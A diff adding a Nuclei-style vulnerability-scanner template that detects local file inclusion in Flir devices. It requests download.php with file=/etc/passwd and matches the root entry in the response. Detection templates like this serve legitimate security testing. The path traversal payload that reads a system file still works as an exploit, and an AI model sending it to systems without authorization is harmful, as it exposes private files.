@@ -1,0 +1,22 @@
+id: flir-path-traversal
+info:
+  name: Flir - Local File Inclusion
+  severity: high
+  tags:
+  - flir
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/download.php?file=/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: and
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
